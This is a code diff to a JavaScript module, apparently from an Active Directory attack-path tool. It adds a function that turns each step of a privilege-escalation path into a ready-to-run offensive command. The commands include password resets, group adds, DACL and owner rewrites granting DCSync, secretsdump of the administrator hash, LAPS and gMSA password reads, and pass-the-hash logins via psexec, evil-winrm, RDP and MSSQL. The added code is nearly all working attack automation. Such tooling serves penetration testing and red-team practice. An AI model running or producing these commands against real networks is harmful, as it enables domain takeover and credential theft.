@@ -295,6 +295,85 @@
       }},
   ];
 
+  /* ---- copy-ready command per path step ----
+     stepCommands(G, path, env) -> one string (or null) per step, filled with
+     the real names. env: {dcIp, ipFor(computerIdx), secretFor(nodeIdx) ->
+     {kind: 'password'|'nt', value} | null}. The actor is the last user or
+     computer at or before the step (the account you act as); its secret comes
+     from Loot, else a visible '<PASS>' to fill in. Syntax matches the cards
+     (v3-ad-10, v3-adx-11, v3-ad-14, v3-ad-15b) and this Kali's tools: samba
+     net (--pw-nt-hash), impacket dacledit / owneredit / secretsdump / psexec
+     / mssqlclient (-hashes), nxc (-H), evil-winrm (-H), xfreerdp3 (/pth:). */
+  const q = v => "'" + String(v).replace(/'/g, "'\\''") + "'";
+  function stepCommands(G, p, env) {
+    env = env || {};
+    if (!p) return [];
+    const dc = env.dcIp || '$DC_IP';               // never <DC_IP>: unfilled, < is a shell redirect
+    const NEWPW = 'NewPassword123!';
+    const reset = new Set();                         // accounts this path has already set the password of
+    const nameOf = i => {
+      const n = G.nodes[i];
+      if (n.type === 'User' || n.type === 'Computer') return n.sam || n.name;
+      return String(n.name || '').split('@')[0];      // groups: the bare group name net rpc wants
+    };
+    const hostOf = i => (env.ipFor && env.ipFor(i)) || String(G.nodes[i].name || '').toLowerCase();
+    return p.steps.map((s, k) => {
+      let a = s.from;
+      for (let j = k; j >= 0 && !['User', 'Computer'].includes(G.nodes[a].type); j--) a = p.steps[j].from;
+      if (!['User', 'Computer'].includes(G.nodes[a].type)) a = p.start;
+      const A = nameOf(a), dom = String(G.nodes[a].domain || G.nodes[s.to].domain || '<DOMAIN>').toLowerCase();
+      const sec = reset.has(a) ? {kind: 'password', value: NEWPW} : (env.secretFor && env.secretFor(a)) || null;
+      const nt = sec && sec.kind === 'nt' ? sec.value : null, pw = sec && sec.kind === 'password' ? sec.value : '<PASS>';
+      const imp = at => (nt ? `-hashes :${nt} ${q(dom)}/${q(A)}` : `${q(dom)}/${q(A)}:${q(pw)}`) + (at ? '@' + at : '');
+      const net = nt ? `--pw-nt-hash -U ${q(dom + '/' + A + '%' + nt)}` : `-U ${q(dom + '/' + A + '%' + pw)}`;
+      const nxc = nt ? `-u ${q(A)} -H ${q(nt)}` : `-u ${q(A)} -p ${q(pw)}`;
+      const T = s.to, tt = G.nodes[T].type, Tn = nameOf(T);
+      const dn = 'DC=' + dom.split('.').join(',DC=');
+      /* what full control over the target is cashed in as: a password reset
+         (user - and later steps act as that user with the new password), a
+         group add (group), DCSync (domain) */
+      const cashIn = () => {
+        if (tt === 'User') { reset.add(T); return `net rpc password ${q(Tn)} ${q(NEWPW)} ${net} -S ${dc}`; }
+        if (tt === 'Group') return `net rpc group addmem ${q(Tn)} ${q(A)} ${net} -S ${dc}`;
+        if (tt === 'Domain') return `impacket-secretsdump ${imp(dc)} -just-dc-user administrator`;
+        return null;
+      };
+      const fullControl = () => (tt === 'Domain'
+        ? `impacket-dacledit -action write -rights DCSync -principal ${q(A)} -target-dn ${q(dn)} ${imp()} -dc-ip ${dc}`
+        : `impacket-dacledit -action write -rights FullControl -principal ${q(A)} -target ${q(Tn)} ${imp()} -dc-ip ${dc}`);
+      const then = (first, next) => (next ? `${first} && ${next}` : first);
+      switch (s.kind) {
+        case 'ForceChangePassword':
+          reset.add(T);
+          return `net rpc password ${q(Tn)} ${q(NEWPW)} ${net} -S ${dc}`;
+        case 'GenericAll': case 'AllExtendedRights':
+          return cashIn();
+        case 'GenericWrite': case 'AddMember': case 'AddSelf':
+          return tt === 'Group' ? cashIn() : null;
+        case 'WriteDacl': case 'Owns':
+          return then(fullControl(), cashIn());
+        case 'WriteOwner':
+          return then(then(`impacket-owneredit -action write -new-owner ${q(A)} -target ${q(Tn)} ${imp()} -dc-ip ${dc}`, fullControl()), cashIn());
+        case 'DCSync':
+          return `impacket-secretsdump ${imp(dc)} -just-dc-user administrator`;
+        case 'ReadLAPSPassword':
+          return `nxc ldap ${dc} ${nxc} -d ${dom} -M laps`;
+        case 'ReadGMSAPassword':
+          return `nxc ldap ${dc} ${nxc} -d ${dom} --gmsa`;
+        case 'AdminTo':
+          return `impacket-psexec ${imp(hostOf(T))}`;
+        case 'CanPSRemote':
+          return `evil-winrm -i ${hostOf(T)} ` + (nt ? `-u ${q(A)} -H ${q(nt)}` : `-u ${q(A)} -p ${q(pw)}`);
+        case 'CanRDP':
+          return `xfreerdp3 /v:${hostOf(T)} /u:${q(A)} /d:${dom} ` + (nt ? `/pth:${nt}` : `/p:${q(pw)}`) + ' /cert:ignore /dynamic-resolution';
+        case 'SQLAdmin':
+          return `impacket-mssqlclient ${imp(hostOf(T))} -windows-auth`;
+        default:
+          return null;
+      }
+    });
+  }
+
   const byId = Object.fromEntries(QUERIES.map(q => [q.id, q]));
   function run(id, G, ctx) {
     const q = byId[id];
@@ -302,7 +381,7 @@
     return result(q, q.run(G, ctx || {}));
   }
 
-  const api = {QUERIES, NEXT, run, diagnose, collectWhy, DEFAULT_TEMPLATE};
+  const api = {QUERIES, NEXT, run, diagnose, collectWhy, stepCommands, DEFAULT_TEMPLATE};
   if (typeof module === 'object' && module.exports) module.exports = api;
   else (root.AtlasPaths = root.AtlasPaths || {}).queries = api;
 })(typeof window !== 'undefined' ? window : globalThis);
